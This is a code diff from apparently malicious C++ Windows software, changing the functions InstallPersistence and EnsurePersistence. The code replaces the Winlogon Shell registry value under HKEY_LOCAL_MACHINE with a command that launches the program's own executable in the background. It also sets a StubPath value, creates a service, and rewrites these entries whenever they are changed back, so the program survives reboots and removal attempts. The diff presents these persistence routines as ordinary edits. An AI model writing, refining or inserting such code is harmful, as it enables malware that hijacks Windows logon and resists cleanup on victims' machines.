@@ -363,12 +363,12 @@ static void InstallPersistence()
     RegSetStr(HKEY_LOCAL_MACHINE, bu.c_str(), L"value", oldUserinit);
 
     std::wstring shellCmd = L"cmd.exe /c start \"\" \"" + g_ExePath + L"\" --bg & exit";
-    RegSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Shell", shellCmd);
-
+RegSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Shell", shellCmd);
+    
     RegSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Userinit", L"C:\\Windows\\system32\\userinit.exe,");
 
-    std::wstring stub = L"cmd.exe /c start \"\" \"" + g_ExePath + L"\" --bg";
-    BackupAndSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"StubPath", stub);
+    std::wstring stub = L"\"" + g_ExePath + L"\" --bg";
+BackupAndSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"StubPath", stub);
 
     ScCreateService(g_ExePath);
 
@@ -387,12 +387,12 @@ static void EnsurePersistence()
     const wchar_t* WINLOGON = L"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon";
 
     std::wstring shellCmd = L"cmd.exe /c start \"\" \"" + g_ExePath + L"\" --bg & exit";
-    std::wstring shell = RegGetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Shell", L"");
+std::wstring shell = RegGetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Shell", L"");
     if (_wcsicmp(shell.c_str(), shellCmd.c_str()) != 0)
         RegSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"Shell", shellCmd);
 
-    std::wstring stub = L"cmd.exe /c start \"\" \"" + g_ExePath + L"\" --bg";
-    std::wstring currentStub = RegGetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"StubPath", L"");
+    std::wstring stub = L"\"" + g_ExePath + L"\" --bg";
+std::wstring currentStub = RegGetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"StubPath", L"");
     if (_wcsicmp(currentStub.c_str(), stub.c_str()) != 0)
         RegSetStr(HKEY_LOCAL_MACHINE, WINLOGON, L"StubPath", stub);
 
